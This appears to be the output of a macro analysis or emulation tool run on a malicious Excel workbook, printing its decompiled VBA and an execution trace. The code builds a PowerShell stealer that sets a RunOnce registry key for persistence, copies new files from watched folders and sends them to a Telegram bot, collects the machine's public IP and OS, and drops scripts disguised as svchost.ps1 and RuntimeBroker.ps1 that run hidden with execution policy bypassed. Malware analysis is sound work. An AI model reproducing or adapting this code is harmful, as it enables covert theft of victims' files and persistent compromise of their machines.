+PCODE:ThisWorkbook:1164                         , Decompiled      , sysObj27 = ((((((sysObj27 & "    $regValue=\'wscript.exe //B //NoLogo ") & Chr(34)) & "\'+$VbsPath+\'") & Chr(34)) & "\'") & nl)
+PCODE:ThisWorkbook:1165                         , Decompiled      , sysObj27 = (((sysObj27 & "    Set-ItemProperty -Path \'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\' -Name \'WinSecUpd\' -Value $regValue -Force -EA 0") & nl) & nl)
+PCODE:ThisWorkbook:1167                         , Decompiled      , comment " Periodic persistence refresh (every hour)"
+PCODE:ThisWorkbook:1168                         , Decompiled      , sysObj27 = (((sysObj27 & "    if((Get-Date).Subtract($lastPersistenceCheck).TotalHours -ge 1)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1169                         , Decompiled      , sysObj27 = ((sysObj27 & "      Install-Persistence") & nl)
+PCODE:ThisWorkbook:1170                         , Decompiled      , sysObj27 = ((sysObj27 & "      $lastPersistenceCheck=Get-Date") & nl)
+PCODE:ThisWorkbook:1171                         , Decompiled      , sysObj27 = ((((sysObj27 & "    ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1173                         , Decompiled      , comment " Update state to show we\'re active"
+PCODE:ThisWorkbook:1174                         , Decompiled      , sysObj27 = ((sysObj27 & "    $global:State.LastUpdate=(Get-Date).ToString()") & nl)
+PCODE:ThisWorkbook:1175                         , Decompiled      , sysObj27 = ((sysObj27 & "    $global:State.HibernationCycles=$cycleCount") & nl)
+PCODE:ThisWorkbook:1176                         , Decompiled      , sysObj27 = (((sysObj27 & "    Save-Logs") & nl) & nl)
+PCODE:ThisWorkbook:1178                         , Decompiled      , sysObj27 = ((((((sysObj27 & "    if(-not(Test-Net))") & Chr(123)) & "continue") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1180                         , Decompiled      , comment " Periodic resume check for any pending items (every 10 minutes)"
+PCODE:ThisWorkbook:1181                         , Decompiled      , sysObj27 = (((sysObj27 & "    if((Get-Date).Subtract($lastResumeCheck).TotalMinutes -gt 10)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1182                         , Decompiled      , sysObj27 = ((sysObj27 & "      $resumed=Resume-Pending") & nl)
+PCODE:ThisWorkbook:1183                         , Decompiled      , sysObj27 = (((((sysObj27 & "      if($resumed -gt 0)") & Chr(123)) & "Send-TG (\'?? [HIBERNATION] Resumed \'+$resumed+\' pending items\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1184                         , Decompiled      , sysObj27 = ((sysObj27 & "      $lastResumeCheck=Get-Date") & nl)
+PCODE:ThisWorkbook:1185                         , Decompiled      , sysObj27 = ((((sysObj27 & "    ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1187                         , Decompiled      , comment " Scan for new/modified files"
+PCODE:ThisWorkbook:1188                         , Decompiled      , sysObj27 = ((sysObj27 & "    $newFiles=@()") & nl)
+PCODE:ThisWorkbook:1189                         , Decompiled      , sysObj27 = (((sysObj27 & "    foreach($folder in $watchFolders)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1190                         , Decompiled      , sysObj27 = (((((sysObj27 & "      if(-not(Test-Path $folder))") & Chr(123)) & "continue") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1191                         , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($ext in $watchExts)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1192                         , Decompiled      , sysObj27 = (((((sysObj27 & "        $files=Get-ChildItem $folder -Filter $ext -ErrorAction SilentlyContinue|Where-Object") & Chr(123)) & "$_.Length-lt 10MB") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1193                         , Decompiled      , sysObj27 = (((sysObj27 & "        foreach($f in $files)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1194                         , Decompiled      , sysObj27 = (((((sysObj27 & "          if(Is-NewOrModified $f.FullName)") & Chr(123)) & "$newFiles+=$f") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1195                         , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1196                         , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1197                         , Decompiled      , sysObj27 = ((((sysObj27 & "    ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1199                         , Decompiled      , sysObj27 = (((sysObj27 & "    if($newFiles.Count-gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1200                         , Decompiled      , sysObj27 = ((sysObj27 & "      Send-TG (\'ALERT: \'+$newFiles.Count+\' new files detected!\')") & nl)
+PCODE:ThisWorkbook:1201                         , Decompiled      , sysObj27 = ((sysObj27 & "      $tmpH=$env:TEMP+\'\\~hb\'+(Get-Random -Min 1000 -Max 9999)") & nl)
+PCODE:ThisWorkbook:1202                         , Decompiled      , sysObj27 = (((sysObj27 & "      New-Item $tmpH -ItemType Directory -Force|Out-Null") & nl) & nl)
+PCODE:ThisWorkbook:1204                         , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($nf in $newFiles)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1205                         , Decompiled      , sysObj27 = ((sysObj27 & "        $id=\'HB_\'+(Get-Date -Format \'yyyyMMddHHmmss\')+\'_\'+$nf.Name") & nl)
+PCODE:ThisWorkbook:1206                         , Decompiled      , sysObj27 = (((sysObj27 & "        if(-not(Is-Sent $id))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1207                         , Decompiled      , sysObj27 = ((sysObj27 & "          $destFile=$tmpH+\'\\\'+$nf.Name") & nl)
+PCODE:ThisWorkbook:1208                         , Decompiled      , sysObj27 = ((sysObj27 & "          Copy-Item $nf.FullName $destFile -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1209                         , Decompiled      , sysObj27 = (((sysObj27 & "          if(Test-Path $destFile)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:1210                         , Decompiled      , sysObj27 = ((sysObj27 & "            $cap=\'[HIBERNATION] \'+$nf.Name+\' from \'+$nf.DirectoryName") & nl)
+PCODE:ThisWorkbook:1211                         , Decompiled      , sysObj27 = (((((sysObj27 & "            if(Send-File $destFile $cap)") & Chr(123)) & "Mark-Sent $id;Save-Logs") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1212                         , Decompiled      , sysObj27 = (((sysObj27 & "          ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1213                         , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1214                         , Decompiled      , sysObj27 = ((((sysObj27 & "      ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1216                         , Decompiled      , sysObj27 = ((sysObj27 & "      Remove-Item $tmpH -Recurse -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:1217                         , Decompiled      , sysObj27 = ((sysObj27 & "      Save-Logs") & nl)
+PCODE:ThisWorkbook:1218                         , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1219                         , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:1220                         , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:1222                         , Decompiled      , comment " Start Hibernation Mode"
+PCODE:ThisWorkbook:1223                         , Decompiled      , sysObj27 = ((sysObj27 & "Start-Hibernation") & nl)
+PCODE:ThisWorkbook:1225                         , Decompiled      , tmpUtil39 = sysObj27
+PCODE:ThisWorkbook:1228                         , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:1229                         , Decompiled      , comment " HELPER FUNCTIONS"
+PCODE:ThisWorkbook:1230                         , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:1233                         , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:1235                         , Declaration     , docData61 As Object
+PCODE:ThisWorkbook:1236                         , Decompiled      , docData61 = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:1238                         , Decompiled      , docData61.setTimeouts(3000, 3000, 5000, 5000)
+PCODE:ThisWorkbook:1239                         , Decompiled      , docData61.Open("GET", "https://api.ipify.org", false)
+PCODE:ThisWorkbook:1240                         , Decompiled      , docData61.send
+PCODE:ThisWorkbook:1242                         , Decompiled      , If (docData61.Status = 200) Then
+PCODE:ThisWorkbook:1243                         , Decompiled      , usrProc97 = docData61.responseText
+PCODE:ThisWorkbook:1244                         , Decompiled      , Else
+PCODE:ThisWorkbook:1245                         , Decompiled      , usrProc97 = "Unknown"
+PCODE:ThisWorkbook:1246                         , Decompiled      , End If
+PCODE:ThisWorkbook:1248                         , Decompiled      , docData61 = nothing
+PCODE:ThisWorkbook:1252                         , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:1254                         , Declaration     , usrMgr81 As Object
+PCODE:ThisWorkbook:1255                         , Decompiled      , usrMgr81 = GetObject("winmgmts:\\\\localhost\\root\\cimv2")
+PCODE:ThisWorkbook:1257                         , Declaration     , docCore77 As Object
+PCODE:ThisWorkbook:1258                         , Decompiled      , docCore77 = usrMgr81.ExecQuery("SELECT Caption FROM Win32_OperatingSystem")
+PCODE:ThisWorkbook:1260                         , Declaration     , appCtrl35 As Object
+PCODE:ThisWorkbook:1261                         , Decompiled      , For Each appCtrl35 In docCore77
+PCODE:ThisWorkbook:1262                         , Decompiled      , datCore86 = appCtrl35.Caption
+PCODE:ThisWorkbook:1263                         , Decompiled      , Exit For
+PCODE:ThisWorkbook:1264                         , Decompiled      , Next
+PCODE:ThisWorkbook:1266                         , Decompiled      , If (datCore86 = "") Then
+PCODE:ThisWorkbook:1267                         , Decompiled      , datCore86 = "Windows"
+PCODE:ThisWorkbook:1268                         , Decompiled      , End If
+PCODE:ThisWorkbook:1272                         , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:1274                         , Declaration     , docData61 As Object
+PCODE:ThisWorkbook:1275                         , Decompiled      , docData61 = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:1277                         , Decompiled      , docData61.setTimeouts(5000, 5000, 10000, 10000)
+PCODE:ThisWorkbook:1279                         , Declaration     , usrMgr50 As String
+PCODE:ThisWorkbook:1280                         , Decompiled      , usrMgr50 = (("https://api.telegram.org/bot" & appRef51) & "/sendMessage")
+PCODE:ThisWorkbook:1282                         , Declaration     , tmpUtil73 As String
+PCODE:ThisWorkbook:1283                         , Decompiled      , tmpUtil73 = (((("chat_id=" & datProc45) & "&text=") & docProc96(datMgr32)) & "&parse_mode=Markdown")
+PCODE:ThisWorkbook:1285                         , Decompiled      , docData61.Open("POST", usrMgr50, false)
+PCODE:ThisWorkbook:1286                         , Decompiled      , docData61.setRequestHeader("Content-Type", "application/x-www-form-urlencoded")
+PCODE:ThisWorkbook:1287                         , Decompiled      , docData61.send(tmpUtil73)
+PCODE:ThisWorkbook:1289                         , Decompiled      , docData61 = nothing
+PCODE:ThisWorkbook:1293                         , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:1295                         , Declaration     , i As Integer
+PCODE:ThisWorkbook:1296                         , Declaration     , usrSvc90 As String
+PCODE:ThisWorkbook:1297                         , Declaration     , datInfo37 As String
+PCODE:ThisWorkbook:1299                         , Decompiled      , For i = 1 To (len datUtil78)
+PCODE:ThisWorkbook:1300                         , Decompiled      , usrSvc90 = Mid(datUtil78, i, 1)
+PCODE:ThisWorkbook:1301                         , Decompiled      , Select Case usrSvc90
+PCODE:ThisWorkbook:1302                         , Decompiled      , Case " "
+PCODE:ThisWorkbook:1303                         , Decompiled      , datInfo37 = (datInfo37 & "%20")
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "!"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "#"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "$"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "&"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "\'"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "("
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case ")"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "*"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "+"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case ","
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "/"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case ":"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case ";"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "="
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "?"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "@"
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "["
+PCODE:ThisWorkbook:1304                         , Decompiled      , Case "]"
+PCODE:ThisWorkbook:1305                         , Decompiled      , datInfo37 = ((datInfo37 & "%") & Hex(Asc(usrSvc90)))
+PCODE:ThisWorkbook:1306                         , Decompiled      , CaseElse
+PCODE:ThisWorkbook:1307                         , Decompiled      , If (Asc(usrSvc90) > 127) Then
+PCODE:ThisWorkbook:1308                         , Decompiled      , datInfo37 = ((datInfo37 & "%") & Hex(Asc(usrSvc90)))
+PCODE:ThisWorkbook:1309                         , Decompiled      , Else
+PCODE:ThisWorkbook:1310                         , Decompiled      , datInfo37 = (datInfo37 & usrSvc90)
+PCODE:ThisWorkbook:1311                         , Decompiled      , End If
+PCODE:ThisWorkbook:1312                         , Decompiled      , End Select
+PCODE:ThisWorkbook:1313                         , Decompiled      , Next
+PCODE:ThisWorkbook:1315                         , Decompiled      , docProc96 = datInfo37
+PCODE:ThisWorkbook:38                            , PartialEvaluation , Sleep(2000)
+PCODE:ThisWorkbook:41                            , CallEvaluation    , cfgRef86()
+PCODE:ThisWorkbook:44                            , PartialEvaluation , Sleep(1500)
+PCODE:ThisWorkbook:47                            , CallEvaluation    , tmpSvc59()
+PCODE:ThisWorkbook:70                            , EnvEmulation      , Environ("COMPUTERNAME") -> ""
+PCODE:ThisWorkbook:71                            , EnvEmulation      , Environ("USERNAME") -> "Public"
+PCODE:ThisWorkbook:106                           , FullEvaluation    , docData61 -> CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:113                           , EnvEmulation      , Environ("COMPUTERNAME") -> ""
+PCODE:ThisWorkbook:114                           , EnvEmulation      , Environ("USERNAME") -> "Public"
+PCODE:ThisWorkbook:115                           , CallEvaluation    , usrProc97()
+PCODE:ThisWorkbook:122                           , CallEvaluation    , datCore86()
+PCODE:ThisWorkbook:123                           , PartialEvaluation , Format(Now, "yyyy-mm-dd hh:nn:ss")
+PCODE:ThisWorkbook:130                           , CallEvaluation    , winCtrl13(datMgr32)
+PCODE:ThisWorkbook:145                           , CallEvaluation    , tmpUtil39()
+PCODE:ThisWorkbook:151                           , EnvEmulation      , Environ("APPDATA") -> "C:\\Users\\Public\\AppData\\Roaming"
+PCODE:ThisWorkbook:152                           , EnvEmulation      , Environ("LOCALAPPDATA") -> "C:\\Users\\Public\\AppData\\Local"
+PCODE:ThisWorkbook:156                           , FullEvaluation    , usrMgr77 -> CreateObject("Scripting.FileSystemObject")
+PCODE:ThisWorkbook:160                           , StringValue       , dataDir -> "C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData"
+PCODE:ThisWorkbook:160                           , HostAction        , usrMgr77[Scripting.FileSystemObject].CreateFolder("C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData")
+PCODE:ThisWorkbook:168                           , StringValue       , backupDir -> "C:\\Users\\Public\\AppData\\Local\\Microsoft\\WindowsApps\\SystemCache"
+PCODE:ThisWorkbook:168                           , HostAction        , usrMgr77[Scripting.FileSystemObject].CreateFolder("C:\\Users\\Public\\AppData\\Local\\Microsoft\\WindowsApps\\SystemCache")
+PCODE:ThisWorkbook:178                           , FullEvaluation    , objObj26[Scripting.TextStream] -> usrMgr77[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1", true)
+PCODE:ThisWorkbook:179                           , HostAction        , objObj26[Scripting.TextStream].Write(datInfo78)
+PCODE:ThisWorkbook:180                           , HostAction        , objObj26[Scripting.TextStream].Close
+PCODE:ThisWorkbook:189                           , FullEvaluation    , objObj26[Scripting.TextStream] -> usrMgr77[Scripting.FileSystemObject].CreateTextFile("C:\\Users\\Public\\AppData\\Local\\Microsoft\\WindowsApps\\SystemCache\\RuntimeBroker.ps1", true)
+PCODE:ThisWorkbook:190                           , HostAction        , objObj26[Scripting.TextStream].Write(datInfo78)
+PCODE:ThisWorkbook:191                           , HostAction        , objObj26[Scripting.TextStream].Close
+PCODE:ThisWorkbook:197                           , FullEvaluation    , datMgr97 -> CreateObject("WScript.Shell")
+PCODE:ThisWorkbook:200                           , StringValue       , datObj87 -> "C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1"
+PCODE:ThisWorkbook:200                           , HostAction        , datMgr97[WScript.Shell].Run("powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -NoProfile -NonInteractive -File \"\"C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1\"\"", 0, 0)
+PCODE:ThisWorkbook:1236                          , FullEvaluation    , docData61 -> CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:1238                          , PartialEvaluation , docData61[MSXML2.ServerXMLHTTP.6.0].setTimeouts(3000, 3000, 5000, 5000)
+PCODE:ThisWorkbook:1239                          , HostAction        , docData61[MSXML2.ServerXMLHTTP.6.0].Open("GET", "https://api.ipify.org", 0)
+PCODE:ThisWorkbook:1240                          , HostAction        , docData61[MSXML2.ServerXMLHTTP.6.0].send
+PCODE:ThisWorkbook:1255                          , FullEvaluation    , usrMgr81[WMI.Service] -> GetObject("winmgmts:\\\\localhost\\root\\cimv2")
+PCODE:ThisWorkbook:1258                          , PartialEvaluation , usrMgr81[WMI.Service].ExecQuery("SELECT Caption FROM Win32_OperatingSystem")
+PCODE:ThisWorkbook:1275                          , FullEvaluation    , docData61 -> CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:1277                          , PartialEvaluation , docData61[MSXML2.ServerXMLHTTP.6.0].setTimeouts(5000, 5000, 10000, 10000)
+PCODE:ThisWorkbook:1283                          , CallEvaluation    , docProc96(datMgr32)
+PCODE:ThisWorkbook:1285                          , HostAction        , docData61[MSXML2.ServerXMLHTTP.6.0].Open("POST", usrMgr50, 0)
+PCODE:ThisWorkbook:1286                          , PartialEvaluation , docData61[MSXML2.ServerXMLHTTP.6.0].setRequestHeader("Content-Type", "application/x-www-form-urlencoded")
+PCODE:ThisWorkbook:1287                          , HostAction        , docData61[MSXML2.ServerXMLHTTP.6.0].send(tmpUtil73)
+PCODE:ThisWorkbook:1299                          , FullEvaluation    , i -> 1
+PCODE:ThisWorkbook:1300                          , PartialEvaluation , Mid(datUtil78, 1, 1)
+PCODE:ThisWorkbook:1305                          , PartialEvaluation , Hex(Asc(usrSvc90))
+PCODE:ThisWorkbook:1305                          , PartialEvaluation , Asc(usrSvc90)
+PCODE:ThisWorkbook:1308                          , PartialEvaluation , Hex(Asc(usrSvc90))
+PCODE:ThisWorkbook:1308                          , PartialEvaluation , Asc(usrSvc90)
